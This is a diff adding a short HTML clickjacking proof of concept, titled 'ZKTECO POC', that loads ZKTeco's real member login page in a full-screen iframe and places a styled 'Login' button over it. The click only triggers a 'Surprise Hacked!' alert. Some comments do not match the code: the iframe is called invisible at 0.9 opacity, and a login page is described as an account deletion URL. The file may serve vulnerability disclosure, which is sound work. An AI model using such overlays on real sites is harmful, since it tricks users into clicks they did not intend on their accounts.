@@ -1,0 +1,53 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>ZKTECO POC</title>
+<style>
+    iframe {
+        position: absolute;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        opacity: 0.9; /* Makes the iframe invisible */
+        z-index: 99;
+    }
+
+    button {
+      z-index: 200;
+    top: 524px;              /* up/down Added px unit */
+    left: 396px;             /* left/right Added px unit */
+    position: relative;
+    background-color:#7ED321;
+    color: white;            /* White text for contrast */
+    padding: 20px 222px;     /* Increase space inside the button */
+    font-size: 12px;         /* Make the text larger */
+    font-weight: none;       /* Bold like the screenshot */
+    border: none;            /* Remove default border */
+    border-radius: 3px;      /* Slightly rounded corners */
+    cursor: pointer;
+    }
+    h1 {
+        top: 300px;
+        position: relative;
+
+    }
+</style>
+</head>
+<body>
+<button onclick="alert('Surprise Hacked!')">Login</button>
+
+<!-- Invisible iframe targeting the account deletion URL -->
+<iframe id="target-frame" src="https://www.zkteco.com/en/member/index/login" frameborder="0"></iframe>
+
+<script>
+    
+    document.getElementById('target-frame').onload = function() {
+        
+        console.log('Iframe has loaded, ready for clickjacking.');
+    };
+</script>
+</body>
+</html>
